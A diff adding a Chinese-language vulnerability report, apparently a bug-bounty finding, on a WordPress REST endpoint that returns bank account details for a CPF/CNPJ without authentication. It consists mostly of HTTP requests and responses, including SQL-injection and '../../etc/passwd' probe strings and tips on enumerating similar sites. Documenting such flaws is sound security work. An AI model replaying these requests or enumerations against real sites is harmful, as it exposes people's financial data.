@@ -1,0 +1,71 @@
+## 目标
+- HOST: <TARGET_HOST>（WordPress + 自研集成插件，Akamai 类前置）
+- 端点: GET /wp-json/<vendor>-<app>/v1/endpoint-integracao
+- 参数: cpf_cnpj（CPF 或 CNPJ，带/不带分隔符均可）
+
+## 1) 枚举自研命名空间
+```http
+GET /wp-json/ HTTP/2
+Host: <TARGET_HOST>
+User-Agent: Mozilla/5.0
+```
+→ 200，namespaces 数组中除 wp/v2、wc/* 外出现 `<vendor>-<app>/v1`。
+
+```http
+GET /wp-json/<vendor>-<app>/v1 HTTP/2
+Host: <TARGET_HOST>
+User-Agent: Mozilla/5.0
+```
+→ 200，路由表列出 /endpoint-integracao 及其参数 schema、methods=["GET"]（permission_callback 实际为公开）。
+
+## 2) 未鉴权命中（无 Cookie / 无 Authorization / 无 X-WP-Nonce）
+```http
+GET /wp-json/<vendor>-<app>/v1/endpoint-integracao?cpf_cnpj=12.345.678/0001-95 HTTP/2
+Host: <TARGET_HOST>
+User-Agent: Mozilla/5.0
+```
+```http
+HTTP/2 200
+content-type: application/json; charset=UTF-8
+
+{"instituicao":"237","agencia":"0450","conta":"12389-1"}
+```
+去掉分隔符同样命中：
+```http
+GET /wp-json/<vendor>-<app>/v1/endpoint-integracao?cpf_cnpj=12345678000195 HTTP/2
+```
+→ 200，同上 body。
+
+## 3) 区分性对照（证伪条件：任意文档号返回同一对象 ⇒ 统一 mock，结论作废）
+```http
+GET ...?cpf_cnpj=12345678000196 HTTP/2
+→ HTTP/2 404
+{"mensagem":"Nenhuma conta bancária encontrada para o documento informado."}
+
+GET ...?cpf_cnpj=00000000000191 → 404 同上
+GET ...?cpf_cnpj=11222333000181 → 404 同上
+GET ...?cpf_cnpj=99999999000191 → 404 同上
+GET ...?cpf_cnpj=60.746.948/0001-12   （真实企业）→ 404 同上
+CPF 405.050.680-79 / 390.533.447-05 / 123.456.789-09 → 全部 404 同上
+```
+
+## 4) 参数被后端消费的证据
+```http
+GET ...?cpf_cnpj=   （空 / 非数字）HTTP/2
+→ HTTP/2 400
+{"erro":"O parâmetro cpf_cnpj é obrigatório."}
+```
+
+## 5) 阴性对照（写进结论，避免夸大）
+```
+cpf_cnpj=12345678909'      → 404（未进 SQL）
+cpf_cnpj=... OR 1=1        → 404
+cpf_cnpj=...;              → 404
+cpf_cnpj=../../etc/passwd  → 400（参数校验挡住）
+```
+结论：缺鉴权的业务查询端点，非 SQLi / 非路径穿越。
+
+## 6) 影响与定级
+- 未授权按文档号查询银行账户 {instituicao, agencia, conta}；无验证码、无速率限制 ⇒ 文档号枚举面。
+- 真实命中集仅测试主体（12345678000195），其余主体不存在 ⇒ 后端仅存测试/沙箱数据 ⇒ medium。
+- 若在同类站点上命中集覆盖真实主体，按实际影响上调；枚举时保持 ≥4s/请求、只做只读 GET。
